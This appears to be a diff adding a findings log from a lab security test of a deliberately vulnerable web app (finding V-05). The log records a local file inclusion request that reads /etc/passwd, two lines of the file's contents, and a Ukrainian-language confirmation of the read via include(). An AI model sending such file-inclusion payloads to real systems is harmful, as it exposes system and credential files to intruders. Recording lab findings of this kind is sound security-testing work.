@@ -1,0 +1,4 @@
+[V-05] GET /vulnerabilities/fi/?page=/etc/passwd  (security=low)
+root:x:0:0:root:/root:/bin/bash
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+[V-05] ПІДТВЕРДЖЕНО: прочитано /etc/passwd контейнера через include()
